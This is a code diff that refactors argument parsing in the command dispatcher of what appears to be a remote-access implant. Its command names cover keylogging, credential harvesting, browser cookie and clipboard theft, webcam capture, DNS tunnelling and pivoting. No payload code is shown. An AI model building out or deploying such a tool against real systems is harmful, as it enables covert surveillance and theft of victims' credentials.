@@ -190,7 +190,7 @@ def run_client(
 
         # --- Command dispatch ---
         if command.startswith("cd "):
-            directory = command[3:]
+            directory = command[len("cd "):]
             ok, msg = change_directory(directory)
             if ok:
                 post_output(msg, "cwd_response")
@@ -297,58 +297,63 @@ def run_client(
             _handle_module(command, post_output)
 
         elif command.startswith("client scan"):
-            _handle_module_cmd("portscan", command[11:].strip(), post_output)
+            _handle_module_cmd("portscan", command[len("client scan"):], post_output)
 
         elif command.startswith("client screenshot"):
             _handle_screenshot(command, base_url, cipher, post_output, get_uri, build_headers, proxy)
 
         elif command.startswith("client keylog"):
-            _handle_module_cmd("keylogger", command[13:].strip(), post_output)
+            _handle_module_cmd("keylogger", command[len("client keylog"):], post_output)
 
         elif command.startswith("client credharvest"):
-            _handle_module_cmd("credharvest", command[18:].strip(), post_output)
+            _handle_module_cmd("credharvest", command[len("client credharvest"):], post_output)
 
         elif command.startswith("client rportfwd"):
-            _handle_module_cmd("rportfwd", command[15:].strip(), post_output)
+            _handle_module_cmd("rportfwd", command[len("client rportfwd"):], post_output)
 
         elif command.startswith("client p2p"):
-            _handle_module_cmd("p2p_pivot", command[10:].strip(), post_output)
+            _handle_module_cmd("p2p_pivot", command[len("client p2p"):], post_output)
 
         elif command.startswith("client dns"):
-            _handle_module_cmd("dns_tunnel", command[10:].strip(), post_output)
+            _handle_module_cmd("dns_tunnel", command[len("client dns"):], post_output)
 
         elif command.startswith("client multiop"):
-            _handle_module_cmd("multi_op", command[14:].strip(), post_output)
+            _handle_module_cmd("multi_op", command[len("client multiop"):], post_output)
 
         elif command.startswith("client enum"):
-            _handle_module_cmd("enum_local", command[11:].strip(), post_output)
+            _handle_module_cmd("enum_local", command[len("client enum"):], post_output)
 
         elif command.startswith("client cookies"):
-            _handle_module_cmd("browser_cookies", command[14:].strip(), post_output)
+            _handle_module_cmd("browser_cookies", command[len("client cookies"):], post_output)
 
         elif command.startswith("client clipboard"):
-            _handle_module_cmd("clipboard_monitor", command[14:].strip(), post_output)
+            _handle_module_cmd("clipboard_monitor", command[len("client clipboard"):], post_output)
 
         elif command.startswith("client host_discovery"):
-            _handle_module_cmd("host_discovery", command[19:].strip(), post_output)
+            _handle_module_cmd("host_discovery", command[len("client host_discovery"):], post_output)
 
         elif command.startswith("client privesc"):
-            _handle_module_cmd("privesc_detect", command[12:].strip(), post_output)
+            _handle_module_cmd("privesc_detect", command[len("client privesc"):], post_output)
 
         elif command.startswith("client webcam"):
-            _handle_module_cmd("webcam_capture", command[12:].strip(), post_output)
+            _handle_module_cmd("webcam_capture", command[len("client webcam"):], post_output)
 
         elif command.startswith("client ad_enum"):
-            _handle_module_cmd("ad_enum", command[12:].strip(), post_output)
+            _handle_module_cmd("ad_enum", command[len("client ad_enum"):], post_output)
 
         elif command.startswith("client alias"):
-            _handle_module_cmd("scripting_api", command[12:].strip(), post_output)
+            # scripting_api's argv starts with its own verb: ["alias", "list"].
+            _handle_module_cmd(
+                "scripting_api", "alias " + command[len("client alias"):].strip(), post_output
+            )
 
         elif command.startswith("client exec"):
-            _handle_module_cmd("scripting_api", command[11:].strip(), post_output)
+            _handle_module_cmd(
+                "scripting_api", "exec " + command[len("client exec"):].strip(), post_output
+            )
 
         elif command.startswith("client report"):
-            _handle_module_cmd("activity_report", command[13:].strip(), post_output)
+            _handle_module_cmd("activity_report", command[len("client report"):], post_output)
 
         elif command.startswith("client kill"):
             _shutdown_resources(pty_session)
